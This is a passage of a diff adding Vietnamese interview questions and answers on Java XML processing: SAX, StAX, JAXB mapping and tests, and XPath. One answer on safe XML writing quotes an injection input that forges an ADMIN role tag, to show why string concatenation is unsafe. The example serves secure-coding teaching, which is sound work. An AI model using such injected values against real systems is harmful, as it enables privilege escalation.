+          Đặc tả SAX cho phép parser **cắt một đoạn văn bản thành nhiều lần gọi `characters(...)` liên tiếp** (do ranh giới bộ đệm đọc I/O, gặp thực thể ký tự `&amp;`, `&lt;` hoặc chuyển sang khối CDATA). Vì vậy, tuyệt đối **không gán đè `value = new String(ch, start, length)`** mà phải nối dồn vào `StringBuilder` cho đến `endElement`.
+
+          **2. Ba tình huống thực tế làm `characters()` bị chia nhỏ**
+          - **Ranh giới bộ đệm đọc (Buffer Boundary):** Ví dụ buffer nội bộ của parser là `8 KB`; nếu một chuỗi dài nằm vắt ngang qua byte thứ `8192`, phần đầu và phần cuối sẽ kích hoạt `characters()` hai lần riêng biệt.
+          - **Thực thể ký tự (`&amp;`, `&lt;`):** Chuỗi `"A &amp; B"` thường khiến parser gọi `characters()` 3 lần: `"A "`, `"&"`, và `" B"`!
+          - **Chú thích hoặc CDATA xen giữa:** Gặp `<!-- comment -->` hay `<![CDATA[...]]>` ở giữa nội dung thẻ cũng tách đoạn text thành nhiều mảnh.
+
+          **3. Ví dụ minh họa**
+          ```java
+          // SAI: Với input "A &amp; B", biến name bị ghi đè mất "A &" và chỉ còn lại " B"!
+          public void characters(char[] ch, int start, int length) {
+              this.name = new String(ch, start, length);
+          }
+          // ĐÚNG: Nối tích lũy bằng append rồi đọc một lần tại endElement
+          public void characters(char[] ch, int start, int length) {
+              this.textBuilder.append(ch, start, length);
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lỗi kinh điển khó phát hiện lúc test nhỏ:** Khi test local với chuỗi ngắn `"Nguyen Van A"` vừa trong buffer và không có `&`, code gán đè `new String(...)` vẫn chạy đúng; chỉ khi lên production gặp tên công ty có `&amp;` hoặc chuỗi dài chạm biên 8 KB thì dữ liệu mới bị cắt cụt mất một nửa!
+          - **Lưu ý mảng `char[] ch`:** Mảng `ch` là buffer dùng lại của parser, chỉ được đọc đúng đoạn `[start, start + length)`, không giữ tham chiếu tới mảng `ch` sau khi hàm return.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Khi các phần tử lặp lại có cùng tên ở nhiều cấp, bạn sẽ quản lý ngữ cảnh đường dẫn khi dùng SAX như thế nào?"
+        knowledge: "Quản lý ngữ cảnh phân cấp trong SAX không có cây DOM sẵn: duy trì ngăn xếp (stack/Deque) đường dẫn thẻ hoặc đối tượng cha hiện hành — đẩy phần tử vào stack ở `startElement` và bật ra ở `endElement` — để phân biệt thẻ trùng tên ở các tầng khác nhau (ví dụ `customer/name` với `item/name`)."
+        answer: |
+          **1. Trả lời trực diện**
+          Vì SAX không lưu cây cha–con tự động, ta duy trì một **ngăn xếp (`Deque<String>`)** lưu đường dẫn thẻ đang mở (đẩy vào ở `startElement`, bật ra ở `endElement`) — hoặc ngăn xếp đối tượng cha — để phân biệt chính xác thẻ trùng tên ở các cấp khác nhau (như `customer/name` với `item/name`).
+
+          **2. Hai kỹ thuật quản lý ngữ cảnh phân cấp trong SAX**
+          - **Ngăn xếp đường dẫn (`Deque<String> pathStack`):** Ở `startElement`, `pathStack.push(localName)` (hoặc nối chuỗi đường dẫn `order/customer/name`); ở `endElement`, `pathStack.pop()`. Dựa vào nút cha trên đỉnh stack (`peek()` sau/trước khi push) để biết `<name>` hiện tại thuộc `customer` hay `item`.
+          - **Ngăn xếp đối tượng / Handler con:** Khi cấu trúc lồng sâu phức tạp (ví dụ thẻ `<category>` lồng đệ quy bên trong `<category>`), đẩy chính đối tượng đang xây dựng vào `Deque<Category>` ở `startElement` và gắn vào cha ở `endElement`.
+
+          **3. Ví dụ minh họa**
+          ```java
+          private final Deque<String> path = new ArrayDeque<>();
+          public void startElement(String u, String ln, String qn, Attributes a) {
+              path.push(ln); // Đỉnh stack là thẻ hiện tại; phần tử kế dưới là thẻ cha
+              buf.setLength(0);
+          }
+          public void endElement(String u, String ln, String qn) {
+              String current = path.pop();
+              String parent = path.peek();
+              if ("name".equals(current) && "customer".equals(parent)) { customer.setName(buf.toString()); }
+              else if ("name".equals(current) && "item".equals(parent)) { item.setName(buf.toString()); }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Phải dùng `ArrayDeque` / `Stack` thay cho biến boolean rời rạc:** Nếu dùng các cờ `inCustomer`, `inItem`, khi gặp cấu trúc đệ quy cùng tên thẻ lồng nhau (như `<node><node/></node>`), một biến boolean `inNode` sẽ bị bật tắt sai ngay khi đóng thẻ con bên trong!
+          - **Gợi ý kiến trúc sạch hơn:** Nếu cấu trúc XML lồng nhiều tầng trùng tên phức tạp mà vẫn cần streaming ít RAM, cân nhắc chuyển sang **StAX** vì ngữ cảnh được giữ tự nhiên ngay trên call stack của các hàm Java lồng nhau (`readCustomer(reader)`, `readItem(reader)`).
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: "Xử lý streaming với StAX, quản lý tài nguyên và ghi XML an toàn"
+    questions:
+      - index: 0
+        question: "Bạn sẽ giải thích cách StAX cho phép ứng dụng chủ động kéo từng sự kiện so với mô hình callback của SAX ra sao?"
+        knowledge: "Sự khác biệt giữa Pull Parsing (StAX: `XMLStreamReader` / `XMLEventReader`) và Push Parsing (SAX): trong StAX, mã ứng dụng chủ động gọi `next()`/`hasNext()` theo vòng lặp tự nhiên, dễ tách hàm con xử lý từng phần tử phức tạp mà không cần nhồi trạng thái phân mảnh vào các hàm callback bị động."
+        answer: |
+          **1. Trả lời trực diện**
+          **SAX (Push)** buộc ứng dụng bị động nhận callback khi parser gọi tới, khiến logic bị xé lẻ vào các biến trạng thái toàn cục; ngược lại, **StAX (Pull)** trao quyền chủ động cho ứng dụng tự kéo sự kiện kế tiếp (`reader.next()`) ngay trong vòng lặp `while` và các hàm con tự nhiên.
+
+          **2. Bảng so sánh SAX (Push) vs StAX (Pull)**
+          | Tiêu chí | SAX (`DefaultHandler`) | StAX (`XMLStreamReader`) |
+          | :--- | :--- | :--- |
+          | **Quyền điều khiển** | Parser nắm vòng lặp, đẩy sự kiện vào callback | Ứng dụng nắm vòng lặp, chủ động gọi `next()` khi sẵn sàng |
+          | **Quản lý ngữ cảnh** | Phải tự giữ `Stack` và cờ trạng thái qua nhiều method | Tách hàm tự nhiên (`parseOrder(reader)` giữ ngữ cảnh trên call stack) |
+          | **Dừng sớm / Hỗ trợ ghi** | Khó dừng giữa chừng (phải ném exception); chỉ đọc | Thoát `break` rất sạch; hỗ trợ cả ghi (`XMLStreamWriter`) |
+
+          **3. Ví dụ minh họa**
+          ```java
+          while (reader.hasNext()) {
+              if (reader.next() == XMLStreamConstants.START_ELEMENT && "Order".equals(reader.getLocalName())) {
+                  OrderDto dto = readSingleOrder(reader); // Truyền reader xuống hàm con xử lý trọn 1 thẻ <Order>
+                  process(dto);
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Cursor API (`XMLStreamReader`) vs Iterator API (`XMLEventReader`):** `XMLStreamReader` nhanh và ít cấp phát object hơn (tốt cho file cực lớn), còn `XMLEventReader` tạo đối tượng `XMLEvent` bất biến dễ truyền qua Stream/hàm con hơn một chút nhưng tốn GC hơn.
+          - **Lưu ý `getElementText()` của StAX:** Gọi `reader.getElementText()` rất gọn cho thẻ lá chỉ chứa text, nhưng nếu bên trong thẻ đó vô tình có thẻ con thì hàm sẽ ném `XMLStreamException`!
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi chỉ cần trích xuất một phần nhỏ của XML lớn, bạn sẽ tổ chức xử lý streaming và dừng đọc hợp lệ như thế nào?"
+        knowledge: "Lợi thế thoát sớm (early termination) của StAX pull parser: ứng dụng chỉ đọc tuần tự đến khi thu đủ phần tử cần thiết rồi thoát vòng lặp và đóng `XMLStreamReader` trong khối `try`/`finally` mà không phải đọc hết phần còn lại của tệp hay ném ngoại lệ giả như SAX."
+        answer: |
+          **1. Trả lời trực diện**
+          Với StAX (`XMLStreamReader`), để trích xuất một phần nhỏ từ tệp XML hàng trăm MB (ví dụ đọc `<Header>` ở đầu hoặc tìm đúng `<Order id="123">`), ta chỉ cần kéo sự kiện trong vòng lặp `while`, lấy xong mục tiêu thì **`break` thoát vòng lặp ngay lập tức** và đóng `reader` + `InputStream` an toàn.
+
+          **2. Cơ chế thoát sớm hợp lệ của StAX**
+          - **Không đọc phần dư phía sau:** Vì parser chỉ đọc luồng byte đến đâu phân tích đến đó, thoát vòng lặp sớm giúp tiết kiệm gần như toàn bộ I/O và CPU cho phần còn lại của tệp.
+          - **Tách điều kiện dừng rõ ràng:** Đếm số bản ghi đã thu hoặc đặt cờ `found = true` để thoát vòng lặp sạch sẽ, không phải ném ngoại lệ giả (`SAXException`) như cách làm gượng trên SAX.
+          - **Xử lý khi cần skip cả một nhánh lớn:** Nếu gặp nhánh `<AuditLogs>` không quan tâm, lướt nhanh đến thẻ đóng tương ứng mà không cấp phát biến lưu nội dung.
+
+          **3. Ví dụ minh họa**
+          ```java
+          String targetOrderDate = null;
+          while (reader.hasNext()) {
+              if (reader.next() == XMLStreamConstants.START_ELEMENT && "CreatedDate".equals(reader.getLocalName())) {
+                  targetOrderDate = reader.getElementText();
+                  break; // Tìm thấy ngay ở dòng đầu -> dừng đọc hàng trăm MB phía sau!
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Đánh đổi khi dừng sớm:** Khi thoát vòng lặp giữa chừng, phần còn lại của tệp XML chưa được parse nên ta **không xác minh được liệu nửa sau của tệp có well-formed hay không** — chỉ dùng kỹ thuật dừng sớm khi không yêu cầu validate toàn tệp.
+          - **Đừng quên đóng cả `InputStream` lẫn `XMLStreamReader`:** Thoát sớm giữa chừng vẫn bắt buộc nằm trong `try-with-resources`/`finally` để giải phóng file descriptor.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ quản lý việc đóng stream, reader và các tài nguyên parser khi lỗi xảy ra giữa quá trình đọc ra sao?"
+        knowledge: "Quản lý vòng đời tài nguyên khi đọc XML streaming: lưu ý `XMLStreamReader.close()` theo đặc tả StAX không tự động đóng `InputStream`/`Reader` nền bên dưới, vì vậy cần đặt `InputStream` trong `try-with-resources` và đóng cả `XMLStreamReader`/`XMLStreamWriter` tường minh trong khối `finally` hoặc lớp bọc `AutoCloseable`."
+        answer: |
+          **1. Trả lời trực diện**
+          Một cạm bẫy lớn của StAX là **`XMLStreamReader.close()` và `XMLStreamWriter.close()` KHÔNG tự động đóng `InputStream`/`OutputStream` nền bên dưới**, đồng thời bản thân chúng cũng **không kế thừa `AutoCloseable`** trong chuẩn JAXP cũ. Do đó phải bọc `InputStream` trong `try-with-resources` và đóng `reader`/`writer` trong `finally`.
+
+          **2. Cơ chế quản lý tài nguyên an toàn khi có ngoại lệ**
+          - **Đóng hai lớp tách biệt:** Mở `InputStream` ở `try (InputStream in = ...)`, bên trong mở `XMLStreamReader` và đóng nó trong `finally` (hoặc tạo một hàm helper `AutoCloseable` bọc `reader::close`).
+          - **Thứ tự đóng với `XMLStreamWriter`:** Khi ghi XML, luôn gọi `writer.flush()` và `writer.close()` **trước** khi `try-with-resources` đóng `OutputStream` để bảo đảm buffer cuối cùng được đẩy ra hết (tránh mất thẻ đóng gốc).
+          - **Xử lý ngoại lệ trong `finally`:** Bọc `close()` bằng `try/catch` (hoặc dùng `AutoCloseable` trong `try-with-resources` Java) để lỗi lúc đóng không nuốt mất ngoại lệ gốc xảy ra lúc parse.
+
+          **3. Ví dụ minh họa**
+          ```java
+          try (InputStream in = Files.newInputStream(path)) {
+              XMLStreamReader reader = xmlInputFactory.createXMLStreamReader(in);
+              try {
+                  parseOrders(reader);
+              } finally {
+                  reader.close(); // Không đóng 'in', nên 'try (InputStream in)' ở ngoài là bắt buộc!
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Rò rỉ File Descriptor (FD Leak):** Rất nhiều developer chỉ gọi `reader.close()` mà quên đóng `FileInputStream` vì nghĩ `reader` đã đóng hộ — trên server chạy lâu sẽ dẫn tới lỗi `Too many open files`!
+          - **Với `XMLStreamWriter`:** Gọi `writer.writeEndDocument()` trước `flush()`/`close()` giúp tự động đóng các thẻ đang mở nếu cần, nhưng nếu lỗi nghiệp vụ xảy ra giữa lúc đang stream ra HTTP response thì không nên cố ghi tiếp một tài liệu hỏng.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ ghi XML từ dữ liệu Java bằng cách nào để bảo đảm escape đúng và không tự nối chuỗi thủ công nguy hiểm?"
+        knowledge: "Sử dụng API ghi XML có cấu trúc (`XMLStreamWriter` của StAX hoặc `Transformer` từ cây DOM) thay vì ghép chuỗi thủ công: bộ ghi chuẩn tự động escape đúng năm ký tự đặc biệt trong văn bản/thuộc tính, kiểm tra cặp thẻ đóng mở hợp lệ và ngăn lỗ hổng XML Injection khi dữ liệu chứa thẻ giả."
+        answer: |
+          **1. Trả lời trực diện**
+          Tuyệt đối không dùng `+`, `String.format` hay `StringBuilder` để ghép chuỗi XML thủ công; thay vào đó hãy dùng **`XMLStreamWriter` (StAX)**, **JAXB Marshaller**, hoặc **DOM + `Transformer`** để engine tự động escape ký tự đặc biệt và bảo đảm cấu trúc thẻ đóng mở hợp lệ.
+
+          **2. Rủi ro của ghép chuỗi thủ công vs Ghi có cấu trúc**
+          - **Lỗi Well-formed & XML Injection:** Nếu nối `"<name>" + userInput + "</name>"`, khi người dùng nhập `"A & B"` sẽ sinh XML hỏng, còn nhập `"A</name><role>ADMIN</role><name>B"` sẽ chèn thẻ XML giả mạo (*XML Injection*)!
+          - **Ghi bằng `XMLStreamWriter`:** Các hàm `writeCharacters(val)` và `writeAttribute(k, val)` tự động escape `&`, `<`, `>`, `"` an toàn; `writeStartElement` / `writeEndElement` đảm bảo cấu trúc lồng hợp lệ và hỗ trợ stream dung lượng lớn không tốn RAM.
+
+          **3. Ví dụ minh họa**
+          ```java
+          // An toàn tuyệt đối: "<role>ADMIN</role>" được escape thành "&lt;role&gt;ADMIN&lt;/role&gt;"
+          writer.writeStartDocument("UTF-8", "1.0");
+          writer.writeStartElement("user");
+          writer.writeAttribute("id", userId);
+          writer.writeStartElement("name");
+          writer.writeCharacters(untrustedUserInput);
+          writer.writeEndElement();
+          writer.writeEndElement();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Phòng chống ký tự điều khiển bất hợp pháp trong XML 1.0:** Chuẩn XML 1.0 cấm các ký tự điều khiển ASCII (như `0x00`–`0x08`, `0x0B`, `0x0C`, `0x0E`–`0x1F`); `XMLStreamWriter` không phải lúc nào cũng tự lọc bỏ chúng giúp bạn, nên cần lọc các ký tự điều khiển không hợp lệ ở chuỗi đầu vào trước khi ghi.
+          - **Format đẹp (Pretty Print):** `XMLStreamWriter` mặc định viết liền một dòng (rất tối ưu kích thước truyền mạng); nếu cần thụt lề dễ đọc khi debug, dùng `Transformer` với `OutputKeys.INDENT = "yes"` hoặc lớp bọc định dạng.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Khi cần tạo tài liệu XML nhiều namespace, bạn sẽ kiểm soát tên đầy đủ và khai báo tiền tố lúc ghi ra sao?"
+        knowledge: "Cơ chế ghi namespace trong `XMLStreamWriter`: phân biệt `writeNamespace`/`writeDefaultNamespace` (ghi thuộc tính `xmlns`) với `setPrefix`/`setDefaultNamespace` (đăng ký ánh xạ ngữ cảnh trong writer), truyền đủ `(prefix, localName, namespaceURI)` khi mở thẻ/viết thuộc tính, và cân nhắc chế độ tự sửa namespace (`IS_REPAIRING_NAMESPACES`) so với khai báo tường minh."
+        answer: |
+          **1. Trả lời trực diện**
+          Khi ghi XML đa namespace bằng `XMLStreamWriter`, ta phải phân biệt rõ **đăng ký ánh xạ ngữ cảnh** (`setPrefix`) với **xuất thuộc tính khai báo thực sự ra XML** (`writeNamespace`), truyền đủ bộ ba `(prefix, localName, namespaceURI)` khi tạo thẻ, hoặc bật `IS_REPAIRING_NAMESPACES` khi muốn writer tự bổ sung `xmlns`.
+
+          **2. Cơ chế hoạt động khi ghi namespace**
+          - **Chế độ tường minh (Mặc định `IS_REPAIRING_NAMESPACES = false`):**
+            1. Gọi `writer.setPrefix("inv", INV_NS)` trước `writeStartElement` (hoặc truyền thẳng prefix vào `writeStartElement("inv", "Invoice", INV_NS)`).
+            2. Ngay sau `writeStartElement`, gọi `writer.writeNamespace("inv", INV_NS)` (hoặc `writeDefaultNamespace(...)`) để thực sự in `xmlns:inv="..."` ra tệp XML!
+          - **Chế độ tự động (`IS_REPAIRING_NAMESPACES = true`):** Writer tự sinh `xmlns` nếu thấy một namespace mới chưa được khai báo trong phạm vi hiện tại — tiện khi kết hợp nhiều đoạn từ thư viện khác nhau, nhưng có thể sinh prefix `ns1`, `ns2` kém gọn.
+
+          **3. Ví dụ minh họa**
+          ```java
+          String ENV = "urn:corp:env", INV = "urn:corp:inv";
+          writer.setPrefix("env", ENV);
+          writer.writeStartElement(ENV, "Envelope");
+          writer.writeNamespace("env", ENV);
+          writer.writeNamespace("inv", INV); // Khai báo tập trung ở gốc cho gọn
+          writer.writeStartElement(INV, "Invoice");
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy kinh điển:** Chỉ gọi `writer.writeStartElement("inv", "Invoice", INV_NS)` mà quên gọi `writer.writeNamespace("inv", INV_NS)` ở chế độ mặc định -> kết quả ra thẻ `<inv:Invoice>` nhưng **thiếu hoàn toàn `xmlns:inv="..."`**, tạo ra XML không hợp lệ namespace!
+          - **Viết thuộc tính thuộc namespace ngoài (như `xsi:nil`):** Phải khai báo `xmlns:xsi` và truyền đúng `writer.writeAttribute("xsi", XSI_NS, "nil", "true")`.
+        readmeRelated:
+          anchorList: []
+  - groupID: 6
+    groupName: "Ánh xạ đối tượng Java với XML bằng JAXB"
+    questions:
+      - index: 0
+        question: "Bạn sẽ lựa chọn JAXB để ánh xạ lớp Java sang XML trong điều kiện nào thay vì tự duyệt DOM hoặc StAX?"
+        knowledge: "Điều kiện phù hợp cho JAXB (Jakarta XML Binding): cấu trúc XML tương đối ổn định theo schema/XSD rõ ràng, kích thước tài liệu vừa phải nằm gọn trong bộ nhớ và cần năng suất cao khi chuyển đổi hai chiều (marshal/unmarshal) giữa POJO/DTO và XML; tránh dùng đơn thuần khi XML quá lớn cần streaming."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta chọn **JAXB (Jakarta XML Binding)** khi cấu trúc XML **ổn định theo XSD/hợp đồng rõ ràng**, kích thước tài liệu **vừa phải nằm gọn trong RAM**, và ứng dụng cần ánh xạ hai chiều (POJO $\leftrightarrow$ XML) nhanh chóng với code sạch thay vì tự duyệt từng nút DOM hay StAX.
+
+          **2. Khi nào chọn JAXB vs DOM vs StAX**
+          | Tình huống | Công nghệ phù hợp nhất | Lý do |
+          | :--- | :--- | :--- |
+          | DTO hóa đơn/đơn hàng vài KB–vài MB theo chuẩn XSD cố định | **JAXB** (kết hợp sinh class từ XSD bằng `xjc`) | Ít code boilerplate, kiểm tra kiểu mạnh tại compile-time |
+          | XML cấu trúc động thay đổi liên tục hoặc chỉ cần đọc 1–2 thẻ nhỏ | **DOM + XPath** (hoặc StAX) | Không cần tạo hàng loạt lớp POJO ánh xạ |
+          | Tệp XML khổng lồ hàng trăm MB chứa hàng trăm nghìn bản ghi | **StAX** (hoặc **StAX + JAXB** theo từng mảnh) | Tránh nạp toàn bộ cây đối tượng gây `OutOfMemoryError` |
+
+          **3. Ví dụ minh họa**
+          ```java
+          // JAXBContext đắt chi phí khởi tạo -> tạo 1 lần dùng chung (Thread-safe),
+          // còn Marshaller/Unmarshaller tạo mới theo từng request (không thread-safe)
+          JAXBContext ctx = JAXBContext.newInstance(InvoiceDto.class);
+          InvoiceDto dto = (InvoiceDto) ctx.createUnmarshaller().unmarshal(safeStreamSource);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lưu ý Thread-safety & Hiệu năng `JAXBContext`:** `JAXBContext` khởi tạo rất nặng (quét reflection) nhưng **thread-safe** $\rightarrow$ bắt buộc cache làm singleton; ngược lại `Marshaller` và `Unmarshaller` **không thread-safe** $\rightarrow$ tạo mới mỗi lần dùng.
+          - **Từ Java 11 trở đi:** `javax.xml.bind` đã bị gỡ khỏi JDK chuẩn, cần khai báo thư viện `jakarta.xml.bind:jakarta.xml.bind-api` và runtime implementation (`org.glassfish.jaxb:jaxb-runtime`).
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ thiết kế ánh xạ JAXB cho phần tử, thuộc tính và danh sách lặp mà không làm lộ chi tiết serialization vào nghiệp vụ ra sao?"
+        knowledge: "Khai báo mapping JAXB (`@XmlRootElement`, `@XmlAccessorType`, `@XmlElement`, `@XmlAttribute`, `@XmlElementWrapper`) kết hợp nguyên tắc tách tầng: đặt annotation ánh xạ lên các lớp DTO/transport chuyên biệt ở tầng adapter (hoặc sinh từ XSD) và chuyển đổi sang domain model thuần thay vì gắn annotation XML trực tiếp vào thực thể nghiệp vụ."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta đặt các annotation JAXB (`@XmlRootElement`, `@XmlElement`, `@XmlAttribute`, `@XmlElementWrapper`) trên **các lớp XML DTO chuyên biệt ở tầng Adapter** (hoặc sinh tự động từ XSD qua `xjc`) rồi map sang Domain Model thuần, tuyệt đối không gắn annotation XML lên các lớp thực thể nghiệp vụ hay JPA Entity.
+
+          **2. Cơ chế ánh xạ JAXB chuẩn & Tách tầng**
+          - **`@XmlAccessorType(XmlAccessType.FIELD)`:** Ánh xạ trực tiếp theo field Java, tránh lỗi trùng tên khi có getter/setter tùy biến.
+          - **`@XmlElementWrapper(name = "items")` + `@XmlElement(name = "item")`:** Tạo đúng cấu trúc danh sách bọc `<items><item>...</item></items>` mà không cần tạo class trung gian thừa cho thẻ bọc.
+          - **Tách tầng (Anti-Corruption Layer):** Khi đối tác đổi tên thẻ XML hoặc đổi namespace v2, chỉ sửa XML DTO và Mapper ở tầng adapter; toàn bộ service nghiệp vụ bên trong không hề bị ảnh hưởng.
+
+          **3. Ví dụ minh họa**
+          ```java
+          @XmlRootElement(name = "Order", namespace = "urn:corp:order")
+          @XmlAccessorType(XmlAccessType.FIELD)
+          public class OrderXmlDto {
+              @XmlAttribute(required = true) private String id;
+              @XmlElementWrapper(name = "Items")
+              @XmlElement(name = "Item") private List<OrderItemXmlDto> items;
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy gắn annotation lên JPA `@Entity`:** Trộn `@Entity` với `@XmlRootElement` dễ gặp lỗi lazy-loading serialization, vòng lặp tham chiếu vô tận cha–con khi marshal, và làm vỡ kiến trúc khi hợp đồng XML thay đổi khác bảng DB.
+          - **Yêu cầu constructor mặc định:** Các lớp JAXB DTO bắt buộc phải có constructor không tham số (có thể đặt `protected`/`private`), điều này không tương thích trực tiếp với Java `record` ở các bản JAXB chuẩn chưa hỗ trợ `record` — dùng class DTO thường hoặc `XmlAdapter` ở tầng adapter.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Khi một trường XML tùy chọn không xuất hiện, bạn sẽ xử lý giá trị mặc định và phân biệt với phần tử rỗng trong Java như thế nào?"
+        knowledge: "Ngữ nghĩa ba trạng thái trong ánh xạ XML–Java của JAXB: phần tử bị bỏ qua (absent -> `null` ở kiểu tham chiếu), phần tử rỗng `<tag/>` (chuỗi rỗng `\"\"` với `String`), và phần tử có `xsi:nil=\"true\"` (`nillable = true`); cùng xử lý `XmlAdapter` và kiểu hộp (`Integer`, `BigDecimal`) thay cho kiểu nguyên thủy để không nhầm thiếu trường với `0`."
+        answer: |
+          **1. Trả lời trực diện**
+          Để phân biệt **thiếu thẻ**, **thẻ rỗng (`<tag/>`)** và **giá trị `0` hợp lệ**, ta phải dùng **kiểu đối tượng (Wrapper types như `Integer`, `BigDecimal`)** thay vì `int`/`double` nguyên thủy, bật `nillable = true` khi dùng `xsi:nil="true"`, và chuẩn hóa chuỗi/giá trị mặc định bằng `XmlAdapter` hoặc ở bước mapping sang domain.
+
+          **2. Bảng hành vi 3 trạng thái khi Unmarshal bằng JAXB**
+          | Trạng thái trong XML | Kết quả trên `String` | Kết quả trên `Integer` / `BigDecimal` | Kết quả trên `int` nguyên thủy (Bẫy!) |
+          | :--- | :--- | :--- | :--- |
+          | **Thiếu thẻ (Absent)** | `null` | `null` | **`0`** (không phân biệt được thiếu với số 0!) |
+          | **Thẻ rỗng `<tag/>`** | `""` (chuỗi rỗng) | `""` $\rightarrow$ lỗi parse số hoặc `null` | `0` hoặc lỗi |
+          | **`<tag xsi:nil="true"/>`** | `null` (nếu `nillable=true`) | `null` (hoặc bọc `JAXBElement<T>` để biết thẻ có mặt nhưng nil) | Lỗi |
+
+          **3. Ví dụ minh họa**
+          ```java
+          @XmlElement(name = "Discount", nillable = true)
+          private BigDecimal discount; // Dùng BigDecimal thay cho double: null = không truyền, 0 = giảm 0 đồng
+          // Nếu cần phân biệt chính xác "Absent" vs "xsi:nil=true": dùng JAXBElement<BigDecimal>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy kiểu nguyên thủy (`int`, `boolean`):** Khi đối tác bỏ qua trường tùy chọn `<limit/>` hoặc không gửi thẻ `<limit>`, dùng `int limit` sẽ tự biến thành `0`, khiến logic tưởng hạn mức bằng 0 đồng!
+          - **Lưu ý `defaultValue` trong Java field:** Nếu gán sẵn `private String status = "NEW";` trên DTO mà XML gửi thẻ rỗng `<status/>`, JAXB sẽ ghi đè thành `""` — cần xử lý rõ quy ước `StringUtils.isBlank` khi map sang domain.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ định nghĩa kiểm thử round-trip marshal và unmarshal để phát hiện mất dữ liệu hoặc thay đổi cấu trúc như thế nào?"
+        knowledge: "Kiểm thử vòng khép kín (round-trip test) cho JAXB: thực hiện chu trình Object -> XML (`Marshaller`) -> Object (`Unmarshaller`) và XML mẫu -> Object -> XML, kết hợp xác thực XSD ở `Unmarshaller`/`Marshaller`, kiểm tra định dạng ngày giờ/số thập phân (`XmlAdapter`), namespace, trường tùy chọn/rỗng và thứ tự phần tử."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta viết kiểm thử **Round-Trip hai chiều**: **(1) `Object -> XML -> Object`** để bảo đảm không mất trường hay sai định dạng qua `XmlAdapter`, và **(2) `XML chuẩn -> Object -> XML`** gắn kèm **`Schema` XSD** trên cả `Marshaller` và `Unmarshaller` để xác minh tài liệu xuất ra vẫn hợp lệ cấu trúc, namespace và thứ tự thẻ.
+
+          **2. Các yếu tố bắt buộc kiểm tra trong Round-Trip Test**
+          - **Gắn `setSchema(schema)` trên cả hai chiều:** `Marshaller.setSchema(xsd)` bắt ngay lỗi quên `required`, sai thứ tự `@XmlType(propOrder=...)` hoặc sai namespace khi xuất XML; `Unmarshaller.setSchema(xsd)` bắt lỗi khi đọc XML mẫu.
+          - **Kiểm tra dữ liệu đặc thù qua `XmlAdapter`:** Ngày giờ có múi giờ (`OffsetDateTime` / `LocalDate`), số `BigDecimal` có chữ số thập phân giữ nguyên scale (`10.50`), và tiếng Việt UTF-8.
+          - **Kiểm tra biến thể thiếu/rỗng:** Đưa vào test cả mẫu đầy đủ lẫn mẫu thiếu trường tùy chọn để khẳng định hai chiều không bị lệch giá trị mặc định.
+
+          **3. Ví dụ minh họa**
+          ```java
+          marshaller.setSchema(orderXsd);
+          StringWriter sw = new StringWriter();
+          marshaller.marshal(originalDto, sw); // Kiểm chứng XML sinh ra hợp lệ XSD 100%
+          unmarshaller.setSchema(orderXsd);
+          OrderXmlDto restored = (OrderXmlDto) unmarshaller.unmarshal(new StringReader(sw.toString()));
+          assertEquals(originalDto, restored);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy so sánh XML bằng `assertEquals(expectedXml, actualXml)`:** Chỉ cần khác thứ tự khai báo `xmlns` hay khoảng trắng xuống dòng là chuỗi XML khác nhau dù tương đương ngữ nghĩa — nên dùng **XMLUnit** (`DiffBuilder.compare(...).ignoreWhitespace()`) để so sánh XML theo cấu trúc.
+          - **Bẫy quên `propOrder`:** Khi `xs:sequence` trong XSD quy định thứ tự thẻ cố định, thiếu `@XmlType(propOrder = {...})` trong class Java tự viết có thể khiến `Marshaller` xuất sai thứ tự thẻ theo JVM khác nhau và gãy khi validate XSD!
+        readmeRelated:
+          anchorList: []
+  - groupID: 7
+    groupName: "Truy vấn XML với XPath"
+    questions:
+      - index: 0
+        question: "Bạn sẽ dùng XPath để chọn một tập nút theo điều kiện mà không cần tự viết nhiều vòng lặp duyệt DOM ra sao?"
+        knowledge: "Cơ chế định vị khai báo của `javax.xml.xpath.XPath`: biên dịch biểu thức `XPathExpression` một lần để tái sử dụng, dùng đường dẫn trục (`/`, `//`), vị từ lọc (`[@attr='val']`, `[price > 10]`) và hàm chuẩn trên cây DOM thay cho chuỗi vòng lặp lồng nhau dễ sai sót."
+        answer: |
+          **1. Trả lời trực diện**
+          Thay vì viết nhiều vòng lặp `for` lồng nhau kiểm tra `getNodeType()` và `getAttribute()`, ta dùng **`javax.xml.xpath.XPath`** biên dịch biểu thức khai báo (`XPathExpression`) để định vị chính xác nút hoặc tập nút theo đường dẫn và vị từ điều kiện trực tiếp trên cây DOM.
+
+          **2. Cơ chế sử dụng XPath sạch và hiệu quả**
+          - **Biểu thức khai báo:** Kết hợp trục dẫn đường (`/order/items/item` hoặc `//item`), vị từ điều kiện (`[@status='PAID' and price > 100000]`) và hàm XPath (`count()`, `text()`, `contains()`).
